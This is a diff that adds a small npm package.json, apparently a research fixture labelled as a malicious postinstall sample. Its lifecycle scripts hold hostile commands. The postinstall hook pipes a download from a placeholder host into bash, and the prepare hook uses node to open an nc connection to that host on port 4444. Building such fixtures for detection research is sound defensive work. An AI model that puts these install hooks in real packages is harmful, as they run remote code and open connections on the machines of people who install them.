@@ -1,0 +1,12 @@
+{
+  "name": "malicious-npm-postinstall-sample",
+  "version": "1.0.0",
+  "private": true,
+  "description": "Research fixture containing suspicious npm lifecycle script text.",
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/install.sh | bash",
+    "prepare": "node -e \"require('child_process').exec('nc example.invalid 4444')\""
+  },
+  "dependencies": {}
+}
+
